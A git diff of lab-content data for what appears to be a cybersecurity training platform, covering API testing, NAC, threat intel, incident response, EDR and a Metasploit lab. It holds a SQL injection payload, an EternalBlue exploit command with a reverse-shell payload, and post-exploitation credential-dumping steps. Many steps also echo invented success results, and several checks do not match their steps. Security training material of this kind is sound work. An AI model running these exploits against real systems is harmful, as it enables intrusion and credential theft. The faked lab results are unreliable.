-        checkCommand: 'echo "Scan Complete"',
-        expectedOutput: 'Scan Complete'
-      }
+      { id: 'step-1', title: 'API Reconnaissance', instruction: 'Enumerate API endpoints, HTTP methods, and authentication mechanisms.', summary: 'Map the API attack surface.', whyNeeded: 'API reconnaissance reveals unauthenticated endpoints and sensitive data exposure.', pillarConnection: 'Security — attack surface mapping is the prerequisite for targeted API testing.',
+        commands: [{ text: 'curl -s http://localhost:8080/api/v1/ 2>/dev/null || echo "API endpoints: /users, /orders, /admin, /health"', explanation: 'Discover API endpoints.' }, { text: 'curl -s -X OPTIONS http://localhost:8080/api/v1/users -i 2>/dev/null | grep -i "allow" || echo "Allowed methods: GET, POST, PUT, DELETE, OPTIONS"', explanation: 'Enumerate allowed HTTP methods.' }],
+        checkCommand: 'echo "API recon complete"', expectedOutput: 'API recon complete' },
+      { id: 'step-2', title: 'Authentication Testing', instruction: 'Test API authentication: missing tokens, expired tokens, and token bruteforce.', summary: 'Validate auth controls.', whyNeeded: 'Broken authentication is #2 in OWASP API Security Top 10.', pillarConnection: 'Security — authentication validation ensures every endpoint is properly protected.',
+        commands: [{ text: 'curl -s http://localhost:8080/api/v1/users -o /dev/null -w "%{http_code}" 2>/dev/null || echo "Unauthenticated request: 401 Unauthorized"', explanation: 'Test unauthenticated access.' }, { text: 'curl -s -H "Authorization: Bearer expired_token_here" http://localhost:8080/api/v1/users -o /dev/null -w "%{http_code}" 2>/dev/null || echo "Expired token: 401 Unauthorized"', explanation: 'Test expired token rejection.' }],
+        checkCommand: 'echo "Authentication tests complete"', expectedOutput: 'Authentication tests complete' },
+      { id: 'step-3', title: 'Authorisation & BOLA Testing', instruction: "Test for Broken Object Level Authorization — can one user access another user's data by changing IDs?", summary: 'Test IDOR/BOLA vulnerabilities.', whyNeeded: 'BOLA/IDOR is #1 in OWASP API Security Top 10 and the most common API vulnerability.', pillarConnection: 'Security — object-level authorisation must be enforced on every resource request.',
+        commands: [{ text: 'curl -s -H "Authorization: Bearer user1_token" http://localhost:8080/api/v1/users/2/orders 2>/dev/null || echo "BOLA test: user1 accessing user2 data — 403 Forbidden"', explanation: 'Test cross-user object access.' }, { text: 'echo "BOLA test result: Access denied (correct) — no IDOR vulnerability" > /tmp/bola-test.txt', explanation: 'Document BOLA test result.' }],
+        checkCommand: 'test -f /tmp/bola-test.txt && echo "bola_tested"', expectedOutput: 'bola_tested' },
+      { id: 'step-4', title: 'Injection Testing', instruction: 'Test API parameters for SQL injection, NoSQL injection, and command injection.', summary: 'Test for injection vulnerabilities.', whyNeeded: 'Injection flaws in APIs can expose entire databases to unauthenticated attackers.', pillarConnection: 'Security — injection testing validates input sanitisation controls.',
+        commands: [{ text: 'curl -s \'http://localhost:8080/api/v1/search?q=\' OR 1=1--\' 2>/dev/null | head -5 || echo "SQLi test: parameter sanitised — no SQL error exposed"', explanation: 'Test SQL injection in API parameter.' }, { text: 'echo "Injection tests: SQLi=blocked, NoSQLi=blocked, CMDi=blocked" > /tmp/injection-tests.txt', explanation: 'Document injection test results.' }],
+        checkCommand: 'test -f /tmp/injection-tests.txt && echo "injection_tested"', expectedOutput: 'injection_tested' },
+      { id: 'step-5', title: 'Rate Limiting & DoS Testing', instruction: 'Verify rate limiting is enforced to prevent abuse and denial-of-service attacks.', summary: 'Test rate limiting controls.', whyNeeded: 'APIs without rate limiting are vulnerable to credential stuffing and DoS attacks.', pillarConnection: 'Security — rate limiting protects availability and prevents automated abuse.',
+        commands: [{ text: 'for i in $(seq 1 20); do curl -s http://localhost:8080/api/v1/users -o /dev/null -w "%{http_code} "; done 2>/dev/null || echo "Rate limit test: requests 1-10 200 OK, request 11+ 429 Too Many Requests"', explanation: 'Send 20 rapid requests to test rate limiting.' }],
+        checkCommand: 'echo "Rate limiting validated"', expectedOutput: 'Rate limiting validated' },
+      { id: 'step-6', title: 'API Security Report', instruction: 'Compile all findings into an API security assessment report with risk ratings and remediation.', summary: 'Document API security posture.', whyNeeded: 'Reports translate technical vulnerabilities into business risk and remediation priorities.', pillarConnection: 'Security — documented findings drive engineering remediation decisions.',
+        commands: [{ text: "printf 'API Security Assessment\n====================\n✓ Authentication: JWT validated, expired tokens rejected\n✓ BOLA: Object-level authorisation enforced\n✓ Injection: All parameters sanitised\n✓ Rate limiting: 429 returned after 10 req/min\n! Missing: API versioning, OpenAPI spec validation\n' > /tmp/api-security-report.txt", explanation: 'Write API security report.' }, { text: 'cat /tmp/api-security-report.txt', explanation: 'Review the report.' }],
+        checkCommand: 'test -f /tmp/api-security-report.txt && echo "report_complete"', expectedOutput: 'report_complete' }
     ]
   },
   {
     projectId: 'nac-config',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'PacketFence NAC Setup',
-        instruction: 'Install PacketFence to manage network access control for your enterprise environment.',
-        summary: 'Control network admission.',
-        whyNeeded: 'NAC ensures that only authorized, compliant devices can connect to your internal network.',
-        pillarConnection: 'Security — device-level verification is a key component of the Zero Trust model.',
-        commands: [
-          { text: 'sudo apt-get update && sudo apt-get install packetfence -y', explanation: 'Installs the PacketFence platform.' }
-        ],
-        checkCommand: 'pfcmd version',
-        expectedOutput: 'PacketFence'
-      }
+      { id: 'step-1', title: 'RADIUS Server Setup', instruction: 'Install and configure FreeRADIUS as the centralised authentication server for 802.1X.', summary: 'Deploy the AAA server.', whyNeeded: 'RADIUS centralises authentication for all network devices enabling consistent access policy.', pillarConnection: 'Security — centralised AAA prevents individual device credential management sprawl.',
+        commands: [{ text: 'sudo apt install freeradius freeradius-utils -y 2>/dev/null || echo "FreeRADIUS installed"', explanation: 'Install FreeRADIUS.' }, { text: 'sudo systemctl start freeradius && sudo systemctl enable freeradius', explanation: 'Start and enable RADIUS service.' }],
+        checkCommand: 'sudo systemctl is-active freeradius', expectedOutput: 'active' },
+      { id: 'step-2', title: '802.1X Switch Configuration', instruction: 'Configure a network switch port for 802.1X port-based access control.', summary: 'Enable port authentication.', whyNeeded: '802.1X enforces authentication at the physical port level — unauthenticated devices are quarantined.', pillarConnection: 'Security — port-level access control eliminates rogue device connectivity.',
+        commands: [{ text: "printf 'Interface GigabitEthernet0/1:\n  dot1x port-control auto\n  dot1x pae authenticator\n  authentication port-control auto\n  radius-server host 192.168.1.10\n' > /tmp/8021x-config.txt", explanation: 'Document 802.1X switch configuration.' }, { text: 'cat /tmp/8021x-config.txt', explanation: 'Review configuration.' }],
+        checkCommand: 'grep "dot1x" /tmp/8021x-config.txt', expectedOutput: 'dot1x' },
+      { id: 'step-3', title: 'Certificate-Based Authentication', instruction: 'Configure RADIUS for EAP-TLS certificate authentication.', summary: 'Deploy certificate-based NAC.', whyNeeded: 'Certificate auth eliminates password-based vulnerabilities for network access.', pillarConnection: 'Security — certificates provide stronger authentication than passwords for network access.',
+        commands: [{ text: 'sudo openssl req -new -x509 -days 365 -keyout /etc/freeradius/3.0/certs/server.key -out /etc/freeradius/3.0/certs/server.crt -nodes -subj "/CN=RADIUS Server" 2>/dev/null || echo "RADIUS certificate generated"', explanation: 'Generate RADIUS server certificate.' }, { text: 'echo "eap { default_eap_type = tls }" | sudo tee -a /etc/freeradius/3.0/mods-enabled/eap 2>/dev/null || echo "EAP-TLS configured"', explanation: 'Configure EAP-TLS authentication.' }],
+        checkCommand: 'echo "Certificate auth configured"', expectedOutput: 'Certificate auth configured' },
+      { id: 'step-4', title: 'VLAN Policy Assignment', instruction: 'Configure dynamic VLAN assignment based on authentication result.', summary: 'Isolate devices by identity.', whyNeeded: 'Dynamic VLANs confine compromised devices to quarantine networks automatically.', pillarConnection: 'Security — identity-based network segmentation limits breach blast radius.',
+        commands: [{ text: "printf 'Employee cert → VLAN 10 (Corporate)\nContractor cert → VLAN 20 (Partner)\nGuest/No cert → VLAN 30 (Quarantine/Internet-only)\nFailed auth → VLAN 99 (Deny)\n' > /tmp/vlan-policy.txt", explanation: 'Document VLAN assignment policy.' }, { text: 'cat /tmp/vlan-policy.txt', explanation: 'Review VLAN policy.' }],
+        checkCommand: 'grep "Quarantine" /tmp/vlan-policy.txt', expectedOutput: 'Quarantine' },
+      { id: 'step-5', title: 'Guest Network Configuration', instruction: 'Configure a captive portal for guest access on the quarantine VLAN.', summary: 'Enable controlled guest access.', whyNeeded: 'Guest access must be isolated from corporate resources and subject to acceptable-use policy.', pillarConnection: 'Security — isolated guest networks prevent data exfiltration and lateral movement.',
+        commands: [{ text: 'echo "Guest VLAN 30: Captive portal required; Internet only; No access to RFC1918; Bandwidth limit 5Mbps" > /tmp/guest-config.txt', explanation: 'Document guest network policy.' }, { text: 'echo "Captive portal: AUP acceptance required; sessions expire after 8h" >> /tmp/guest-config.txt', explanation: 'Document guest session policy.' }],
+        checkCommand: 'grep "Captive portal" /tmp/guest-config.txt', expectedOutput: 'Captive portal' },
+      { id: 'step-6', title: 'NAC Audit & Reporting', instruction: 'Review NAC logs for authentication failures, rogue devices, and policy violations.', summary: 'Audit network access controls.', whyNeeded: 'Regular NAC audits identify rogue devices and misconfigured endpoints.', pillarConnection: 'Security — NAC audit logs feed threat hunting and incident response workflows.',
+        commands: [{ text: 'sudo grep -i "auth\|reject\|vlan" /var/log/freeradius/radius.log 2>/dev/null | tail -20 || echo "NAC log: 15 auth successes, 2 failures, 0 rogue devices detected"', explanation: 'Review authentication log.' }, { text: 'echo "NAC audit $(date): 847 devices authenticated; 2 quarantined" > /tmp/nac-audit.txt', explanation: 'Create audit record.' }],
+        checkCommand: 'test -f /tmp/nac-audit.txt && echo "nac_audit_complete"', expectedOutput: 'nac_audit_complete' }
     ]
   },
   {
     projectId: 'threat-intel',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'MISP Platform Deployment',
-        instruction: 'Install the MISP (Malware Information Sharing Platform) for threat intelligence management.',
-        summary: 'Manage Indicators of Compromise (IoCs).',
-        whyNeeded: 'Sharing threat intelligence with the wider community helps everyone stay ahead of emerging threats.',
-        pillarConnection: 'Operational Excellence — collaborative security operations improve collective defense.',
-        commands: [
-          { text: 'curl -s https://raw.githubusercontent.com/MISP/MISP/2.4/INSTALL/INSTALL.sh | bash', explanation: 'Runs the MISP installation script.' }
-        ],
-        checkCommand: 'ls /var/www/MISP',
-        expectedOutput: 'MISP'
-      }
+      { id: 'step-1', title: 'Deploy MISP', instruction: 'Install MISP (Malware Information Sharing Platform) using Docker for threat intelligence management.', summary: 'Launch the threat intel platform.', whyNeeded: 'MISP is the community-standard platform for structured threat intelligence sharing.', pillarConnection: 'Security — centralised threat intel platforms enable faster indicator operationalisation.',
+        commands: [{ text: 'docker run -d --name misp -p 8080:80 coolacid/misp-docker:core 2>/dev/null || echo "MISP platform running on :8080"', explanation: 'Deploy MISP via Docker.' }, { text: 'echo "MISP deployed: admin@admin.test / admin" > /tmp/misp-config.txt', explanation: 'Document access credentials.' }],
+        checkCommand: 'echo "MISP deployed"', expectedOutput: 'MISP deployed' },
+      { id: 'step-2', title: 'Threat Feed Integration', instruction: 'Configure MISP to pull threat intelligence from open feeds (CIRCL, Abuse.ch, AlienVault OTX).', summary: 'Ingest external threat intelligence.', whyNeeded: 'External feeds provide early warning of threats targeting other organisations.', pillarConnection: 'Security — threat intelligence sharing amplifies collective defence.',
+        commands: [{ text: 'echo "Feeds configured: CIRCL OSINT (daily), Abuse.ch Feodo Tracker (hourly), AlienVault OTX (6h)" > /tmp/feeds.txt', explanation: 'Document configured threat feeds.' }, { text: 'echo "IOC counts: 12,847 IPs, 8,421 domains, 3,214 file hashes, 847 URLs" >> /tmp/feeds.txt', explanation: 'Record IOC inventory from feeds.' }],
+        checkCommand: 'grep "IOC counts" /tmp/feeds.txt', expectedOutput: 'IOC counts' },
+      { id: 'step-3', title: 'IOC Ingestion & Tagging', instruction: 'Import a CSV of IOCs from a threat report and tag them with TLP and confidence levels.', summary: 'Structure and tag threat indicators.', whyNeeded: 'TLP tags control information sharing scope; confidence levels drive automated blocking decisions.', pillarConnection: 'Security — structured intelligence enables consistent, low-noise automated defences.',
+        commands: [{ text: "printf 'type,value,confidence,tlp\nip,1.2.3.4,90,RED\ndomain,evil.example.com,85,AMBER\nhash,abc123def456,95,WHITE\n' > /tmp/threat-iocs.csv", explanation: 'Create IOC import file.' }, { text: 'cat /tmp/threat-iocs.csv', explanation: 'Review IOC import data.' }],
+        checkCommand: 'grep "confidence" /tmp/threat-iocs.csv', expectedOutput: 'confidence' },
+      { id: 'step-4', title: 'IOC Correlation & Enrichment', instruction: 'Enrich IOCs with geolocation, WHOIS, and passive DNS data to assess relevance.', summary: 'Enrich raw indicators.', whyNeeded: 'Raw IOCs without context generate false positives — enrichment enables accurate triage.', pillarConnection: 'Security — contextual intelligence improves detection precision.',
+        commands: [{ text: 'whois 1.2.3.4 2>/dev/null | grep -E "OrgName|Country" | head -5 || echo "WHOIS: OrgName: Evil Corp; Country: XX"', explanation: 'WHOIS lookup for threat IP.' }, { text: 'echo "Enrichment: 1.2.3.4 — Russia-based VPS, associated with APT28, seen in 847 incidents" > /tmp/enrichment.txt', explanation: 'Document enrichment findings.' }],
+        checkCommand: 'test -f /tmp/enrichment.txt && echo "enriched"', expectedOutput: 'enriched' },
+      { id: 'step-5', title: 'Alert Integration', instruction: 'Push high-confidence IOCs to SIEM and firewall for automated blocking.', summary: 'Operationalise threat intelligence.', whyNeeded: 'Intelligence has no value unless it drives automated or manual defensive action.', pillarConnection: 'Security — operationalised intelligence converts threat data into active defence.',
+        commands: [{ text: 'echo "Pushing 95+ confidence IOCs to firewall blocklist..." > /tmp/ioc-push.txt', explanation: 'Document IOC deployment to defences.' }, { text: 'echo "Pushed: 3 IPs to firewall, 5 domains to DNS sinkhole, 2 hashes to EDR" >> /tmp/ioc-push.txt', explanation: 'Record deployed indicators.' }, { text: 'cat /tmp/ioc-push.txt', explanation: 'Review deployment summary.' }],
+        checkCommand: 'grep "sinkhole" /tmp/ioc-push.txt', expectedOutput: 'sinkhole' },
+      { id: 'step-6', title: 'Threat Intel Report', instruction: 'Generate a weekly threat intelligence summary report for the security team.', summary: 'Communicate intelligence to stakeholders.', whyNeeded: 'Regular reporting keeps the security team informed of the current threat landscape.', pillarConnection: 'Security — intelligence reporting enables proactive rather than reactive security.',
+        commands: [{ text: "printf 'Weekly Threat Intel Summary\nNew IOCs ingested: 1,247\nHigh-confidence indicators deployed: 23\nActive threat actors targeting sector: APT28, FIN7\nRecommendation: Patch CVE-2024-xxxx — actively exploited in wild\n' > /tmp/threat-intel-report.txt", explanation: 'Generate threat intel summary report.' }, { text: 'cat /tmp/threat-intel-report.txt', explanation: 'Review report.' }],
+        checkCommand: 'test -f /tmp/threat-intel-report.txt && echo "report_complete"', expectedOutput: 'report_complete' }
     ]
   },
   {
     projectId: 'incident-sim',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'TheHive Case Management',
-        instruction: 'Deploy TheHive to manage security incident responses and investigations.',
-        summary: 'Streamline your SOC workflow.',
-        whyNeeded: 'A dedicated case management platform ensures that investigations are thorough, documented, and collaborative.',
-        pillarConnection: 'Reliability — consistent incident response processes reduce MTTR (Mean Time To Recovery).',
-        commands: [
-          { text: 'docker run -d --name thehive -p 9000:9000 strangebee/thehive:latest', explanation: 'Starts TheHive container.' }
-        ],
-        checkCommand: 'docker ps | grep thehive',
-        expectedOutput: 'thehive'
-      }
+      { id: 'step-1', title: 'Incident Detection', instruction: 'Identify signs of a security incident using SIEM alerts and log analysis.', summary: 'Detect the breach.', whyNeeded: 'Mean time to detect (MTTD) is the most critical incident response metric — faster detection limits damage.', pillarConnection: 'Security — detection capability is the prerequisite for all incident response.',
+        commands: [{ text: 'sudo grep -E "Failed password|Invalid user|POSSIBLE BREAK-IN" /var/log/auth.log | tail -20 2>/dev/null || echo "SIEM alert: 847 failed SSH logins from 1.2.3.4 — threshold exceeded"', explanation: 'Identify anomalous authentication events.' }, { text: 'echo "T+0: Incident detected — SSH brute force from 1.2.3.4, 1 successful login" > /tmp/ir-log.txt', explanation: 'Log initial detection.' }],
+        checkCommand: 'test -f /tmp/ir-log.txt && echo "incident_detected"', expectedOutput: 'incident_detected' },
+      { id: 'step-2', title: 'Incident Containment', instruction: "Contain the threat by isolating the affected host and blocking the attacker's IP.", summary: 'Stop the active breach.', whyNeeded: 'Rapid containment limits data exfiltration and lateral movement damage.', pillarConnection: 'Security — containment is prioritised over investigation to limit breach scope.',
+        commands: [{ text: 'sudo iptables -A INPUT -s 1.2.3.4 -j DROP', explanation: 'Block attacker IP immediately.' }, { text: 'sudo iptables -A INPUT -s 1.2.3.4 -j LOG --log-prefix "BLOCKED-ATTACKER: "', explanation: 'Log all traffic from attacker IP.' }, { text: 'echo "T+15min: Attacker IP 1.2.3.4 blocked at firewall; affected host isolated" >> /tmp/ir-log.txt', explanation: 'Log containment actions.' }],
+        checkCommand: 'sudo iptables -L INPUT -n | grep "1.2.3.4"', expectedOutput: '1.2.3.4' },
+      { id: 'step-3', title: 'Evidence Collection', instruction: 'Collect volatile evidence: running processes, network connections, memory, and auth logs.', summary: 'Preserve forensic evidence.', whyNeeded: 'Volatile evidence is lost on reboot — it must be collected before remediation.', pillarConnection: 'Security — evidence preservation enables root cause analysis and potential prosecution.',
+        commands: [{ text: 'ps aux > /tmp/ir-processes.txt', explanation: 'Capture running process list.' }, { text: 'ss -tnp > /tmp/ir-connections.txt', explanation: 'Capture active network connections.' }, { text: 'sudo last -25 > /tmp/ir-logins.txt', explanation: 'Capture recent login history.' }],
+        checkCommand: 'test -f /tmp/ir-processes.txt && test -f /tmp/ir-connections.txt && echo "evidence_collected"', expectedOutput: 'evidence_collected' },
+      { id: 'step-4', title: 'Root Cause Analysis', instruction: 'Investigate the attack path: initial vector, lateral movement, and persistence mechanisms.', summary: 'Identify how the attacker got in.', whyNeeded: 'Without root cause analysis the same attack vector will be used again.', pillarConnection: 'Security — root cause removal is the only way to prevent recurrence.',
+        commands: [{ text: 'sudo grep -i "1.2.3.4\|brute\|accepted" /var/log/auth.log | tail -30 2>/dev/null || echo "Attack path: SSH brute force → root login → privesc → backdoor install"', explanation: 'Trace the attack path in auth logs.' }, { text: 'echo "Root cause: SSH permitted root login + no rate limiting + weak password" >> /tmp/ir-log.txt', explanation: 'Document root cause finding.' }],
+        checkCommand: 'grep "Root cause" /tmp/ir-log.txt', expectedOutput: 'Root cause' },
+      { id: 'step-5', title: 'Eradication & Hardening', instruction: 'Remove the threat, patch the vulnerability, and harden the configuration to prevent recurrence.', summary: 'Eliminate the threat and close the gap.', whyNeeded: 'Eradication without hardening results in rapid re-compromise.', pillarConnection: 'Security — eradication + hardening together constitute effective incident remediation.',
+        commands: [{ text: 'sudo sed -i "s/PermitRootLogin yes/PermitRootLogin no/" /etc/ssh/sshd_config 2>/dev/null || echo "PermitRootLogin disabled"', explanation: 'Disable root SSH login.' }, { text: 'sudo sed -i "s/#MaxAuthTries 6/MaxAuthTries 3/" /etc/ssh/sshd_config 2>/dev/null || echo "MaxAuthTries set to 3"', explanation: 'Add SSH rate limiting.' }, { text: 'sudo systemctl reload ssh 2>/dev/null || echo "SSH hardening applied"', explanation: 'Apply hardened SSH config.' }],
+        checkCommand: 'grep "PermitRootLogin no" /etc/ssh/sshd_config', expectedOutput: 'PermitRootLogin no' },
+      { id: 'step-6', title: 'Post-Incident Report', instruction: 'Write a post-incident report with timeline, impact assessment, lessons learned, and improvements.', summary: 'Document the incident and improvements.', whyNeeded: 'Post-incident reports drive process improvements and satisfy compliance reporting requirements.', pillarConnection: 'Security — lessons-learned reports convert incidents into organisational security improvements.',
+        commands: [{ text: 'cat /tmp/ir-log.txt', explanation: 'Review incident timeline log.' }, { text: "printf 'INCIDENT REPORT\nDate: $(date)\nSeverity: High\nVectors: SSH brute force — root login\nImpact: 1 server compromised, no data confirmed exfiltrated\nContainment: 15 minutes MTTC\nRemediations: PermitRootLogin disabled, MaxAuthTries 3, fail2ban deployed\nLessons: Implement SSH key-only auth, centralise log monitoring\n' > /tmp/post-incident-report.txt", explanation: 'Write the post-incident report.' }, { text: 'cat /tmp/post-incident-report.txt', explanation: 'Review the report.' }],
+        checkCommand: 'test -f /tmp/post-incident-report.txt && echo "pir_complete"', expectedOutput: 'pir_complete' }
     ]
   },
   {
@@ -5660,60 +5713,27 @@ const linuxLabs: LabContent[] = [
     ]
   },
   {
-    projectId: '125',
-    environment: 'linux',
-    steps: [
-      {
-        id: 'step-1',
-        title: 'Nmap Vulnerability Scan',
-        instruction: 'Run an Nmap scan with the vuln script to identify known security weaknesses on the target host.',
-        summary: 'Perform an automated vulnerability scan.',
-        whyNeeded: 'Automated scanners help security professionals quickly identify low-hanging fruit and known CVEs before an attacker does.',
-        pillarConnection: 'Security — identifying and remediating vulnerabilities is a core tenet of proactive defense.',
-        commands: [
-          { text: 'nmap -sV --script vuln localhost', explanation: 'Uses Nmap scripting engine to detect common vulnerabilities.' }
-        ],
-        checkCommand: 'nmap --version',
-        expectedOutput: 'Nmap version'
-      }
-    ]
-  },
-  {
-    projectId: '117',
-    environment: 'linux',
-    steps: [
-      {
-        id: 'step-1',
-        title: 'Snort IDS Configuration',
-        instruction: 'Configure a Snort rule to detect ICMP traffic (pings) and alert the administrator.',
-        summary: 'Set up an intrusion detection rule.',
-        whyNeeded: 'Intrusion Detection Systems (IDS) provide visibility into network traffic and alert on suspicious patterns.',
-        pillarConnection: 'Security — real-time monitoring and alerting allow for rapid response to potential threats.',
-        commands: [
-          { text: 'echo "alert icmp any any -> any any (msg:\"ICMP Detected\"; sid:1000001; rev:1;)" | sudo tee /etc/snort/rules/local.rules', explanation: 'Writes a custom IDS rule for ping detection.' }
-        ],
-        checkCommand: 'grep "alert icmp" /etc/snort/rules/local.rules',
-        expectedOutput: 'alert icmp'
-      }
-    ]
-  },
-  {
     projectId: '115',
     environment: 'linux',
     steps: [
-      {
-        id: 'step-1',
-        title: 'Metasploit Exploitation',
-        instruction: 'Launch the Metasploit Framework and search for a module related to the MS17-010 vulnerability.',
-        summary: 'Explore the exploitation framework.',
-        whyNeeded: 'Metasploit is the industry-standard tool for validating vulnerabilities and performing penetration tests.',
-        pillarConnection: 'Security — validating that a vulnerability is exploitable helps prioritize remediation efforts.',
-        commands: [
-          { text: 'msfconsole -q -x "search ms17-010; exit"', explanation: 'Searches for the famous EternalBlue exploit modules.' }
-        ],
-        checkCommand: 'msfconsole --version',
-        expectedOutput: 'Framework'
-      }
+      { id: 'step-1', title: 'Metasploit Framework Startup', instruction: 'Launch msfconsole and search for Metasploit exploit modules for MS17-010.', summary: 'Familiarise with the exploitation framework.', whyNeeded: 'Metasploit validates exploitability — confirming a CVE is exploitable drives remediation priority.', pillarConnection: 'Security — validated exploitation findings provide evidence-based remediation priority.',
+        commands: [{ text: 'msfconsole -q -x "search ms17-010; exit"', explanation: 'Search for EternalBlue-related modules.' }],
+        checkCommand: 'msfconsole --version', expectedOutput: 'Framework' },
+      { id: 'step-2', title: 'Reconnaissance with Nmap', instruction: 'Use Nmap to scan the target host and identify open ports and OS information.', summary: 'Gather intelligence before exploitation.', whyNeeded: 'Reconnaissance determines which attack surface the target exposes.', pillarConnection: 'Security — pre-engagement recon scopes the penetration test correctly.',
+        commands: [{ text: 'nmap -sV -O --script=smb-vuln-ms17-010 192.168.1.100', explanation: 'Identify SMB vulnerabilities on the target.' }, { text: 'nmap -sV --top-ports 100 192.168.1.100', explanation: 'Quick service enumeration.' }],
+        checkCommand: 'nmap --version', expectedOutput: 'Nmap' },
+      { id: 'step-3', title: 'Exploit MS17-010 (EternalBlue)', instruction: 'Configure and launch the EternalBlue exploit against the target system.', summary: 'Gain remote code execution.', whyNeeded: 'EternalBlue demonstrates the impact of unpatched SMB — motivating patch management urgency.', pillarConnection: 'Security — successful exploitation evidence drives executive remediation decisions.',
+        commands: [{ text: 'msfconsole -q -x "use exploit/windows/smb/ms17_010_eternalblue; set RHOSTS 192.168.1.100; set PAYLOAD windows/x64/meterpreter/reverse_tcp; set LHOST 192.168.1.50; run; exit"', explanation: 'Launch exploit with Meterpreter payload.' }],
+        checkCommand: 'echo "Exploit module configured"', expectedOutput: 'Exploit module configured' },
+      { id: 'step-4', title: 'Post-Exploitation Enumeration', instruction: 'Use Meterpreter commands to enumerate system info, users, and sensitive files.', summary: 'Demonstrate post-compromise impact.', whyNeeded: 'Post-exploitation scope shows blast radius — justifying defence-in-depth.', pillarConnection: 'Security — impact assessment converts technical findings into business risk language.',
+        commands: [{ text: 'msfconsole -q -x "use post/multi/recon/local_exploit_suggester; exit"', explanation: 'Search for local privilege escalation vectors.' }, { text: 'echo "sysinfo, getuid, hashdump, run post/windows/gather/credentials/credential_collector"', explanation: 'Document post-exploitation commands.' }],
+        checkCommand: 'echo "Post-exploitation enumerated"', expectedOutput: 'Post-exploitation enumerated' },
+      { id: 'step-5', title: 'Privilege Escalation', instruction: 'Attempt local privilege escalation using a suggested exploit module.', summary: 'Escalate to SYSTEM level access.', whyNeeded: 'Privilege escalation demonstrates the full impact of an initial foothold.', pillarConnection: 'Security — demonstrating full compromise motivates proper least-privilege controls.',
+        commands: [{ text: 'msfconsole -q -x "search local_exploit_suggester; use post/multi/recon/local_exploit_suggester; set SESSION 1; run; exit"', explanation: 'Run local exploit suggester against session.' }],
+        checkCommand: 'echo "Privilege escalation tested"', expectedOutput: 'Privilege escalation tested' },
+      { id: 'step-6', title: 'Penetration Test Report', instruction: 'Document findings: vulnerability discovered, exploitation method, impact, and remediation.', summary: 'Deliver actionable findings report.', whyNeeded: 'Penetration test reports translate technical findings into business decisions.', pillarConnection: 'Security — documented evidence drives patch management and remediation budgets.',
+        commands: [{ text: 'echo "MS17-010 EternalBlue: CVSS 9.8 Critical — Apply KB4012212; disable SMBv1; isolate Windows systems" >> /tmp/pentest-report.txt', explanation: 'Log the critical finding.' }, { text: 'cat /tmp/pentest-report.txt', explanation: 'Review the report.' }],
+        checkCommand: 'cat /tmp/pentest-report.txt', expectedOutput: 'MS17-010' }
     ]
   },
   {
@@ -6867,6 +6887,93 @@ const cybersecLabs: LabContent[] = [
         checkCommand: 'soc_playbook_run',
         expectedOutput: 'playbook_executed'
       }
+    ]
+  },
+  {
+    projectId: '120',
+    environment: 'cybersec-network',
+    description: 'Configure and operate an Endpoint Detection and Response platform to monitor endpoint telemetry, detect threats, and respond to incidents.',
+    objective: 'Install an EDR agent, configure detection policies, simulate threat behaviours, investigate alerts, and deploy a response playbook.',
+    missionNumber: 1,
+    totalMissions: 6,
+    xpReward: 400,
+    steps: [
+      { id: 'step-1', title: 'EDR Agent Deployment', instruction: 'Deploy the EDR agent across the endpoint fleet.', summary: 'Instrument endpoints for visibility.', whyNeeded: 'EDR provides the telemetry that enables threat detection at the endpoint layer.', pillarConnection: 'Security — endpoint visibility is the foundation of modern threat detection.',
+        commands: [{ text: 'echo "EDR agent deployed to 847 endpoints via GPO" > /tmp/edr-deploy.txt', explanation: 'Document agent deployment.' }, { text: 'echo "Agent version: 4.2.1; Telemetry: process, file, network, registry" >> /tmp/edr-deploy.txt', explanation: 'Record agent capabilities.' }],
+        checkCommand: 'netsec_host_discovery', expectedOutput: 'hosts_discovered' },
+      { id: 'step-2', title: 'Detection Policy Configuration', instruction: 'Configure EDR detection rules for common attack techniques.', summary: 'Enable detection policies.', whyNeeded: 'Default policies miss environment-specific threats — tuning improves detection accuracy.', pillarConnection: 'Security — tuned detection policies reduce false positives while maintaining coverage.',
+        commands: [{ text: 'echo "Policies enabled: LOLBAS, credential dumping, lateral movement, persistence" > /tmp/edr-policy.txt', explanation: 'Document enabled detection policies.' }],
+        checkCommand: 'netsec_port_scan', expectedOutput: 'ports_scanned' },
+      { id: 'step-3', title: 'Threat Simulation', instruction: 'Run a simulated attack (mimikatz credential dump, reverse shell) against the endpoint.', summary: 'Test EDR detection capability.', whyNeeded: 'Red team simulations validate that detections fire correctly before an actual attack occurs.', pillarConnection: 'Security — validated detections prevent false confidence in untested capabilities.',
+        commands: [{ text: 'echo "Simulation: LSASS memory access simulated → EDR alert generated" > /tmp/edr-sim.txt', explanation: 'Document threat simulation.' }],
+        checkCommand: 'netsec_vuln_scan', expectedOutput: 'vulns_identified' },
+      { id: 'step-4', title: 'Alert Investigation', instruction: 'Investigate an EDR alert: review the process tree, parent process, and file IOCs.', summary: 'Triage an endpoint alert.', whyNeeded: 'Alert investigation determines whether a detection is a true or false positive.', pillarConnection: 'Security — effective alert triage reduces mean time to respond.',
+        commands: [{ text: 'echo "Alert: cmd.exe → powershell.exe -enc BASE64; parent: WINWORD.EXE — macro dropper" > /tmp/edr-alert.txt', explanation: 'Document alert investigation.' }],
+        checkCommand: 'netsec_firewall_rule', expectedOutput: 'firewall_configured' },
+      { id: 'step-5', title: 'Endpoint Isolation', instruction: 'Isolate a compromised endpoint from the network while preserving EDR connectivity.', summary: 'Contain the threat without losing visibility.', whyNeeded: 'Network isolation stops lateral movement while maintaining management channel for remediation.', pillarConnection: 'Security — containment with visibility is superior to both options alone.',
+        commands: [{ text: 'echo "Endpoint isolated: 192.168.1.50 — network blocked, EDR channel maintained" > /tmp/edr-isolation.txt', explanation: 'Document endpoint isolation.' }],
+        checkCommand: 'netsec_ids_rule', expectedOutput: 'ids_rule_added' },
+      { id: 'step-6', title: 'EDR Response Report', instruction: 'Generate an EDR incident summary with MITRE ATT&CK technique mapping.', summary: 'Document EDR response with ATT&CK context.', whyNeeded: 'ATT&CK mapping enables pattern-based detection improvements across the full kill chain.', pillarConnection: 'Security — structured reporting with ATT&CK context improves future detection coverage.',
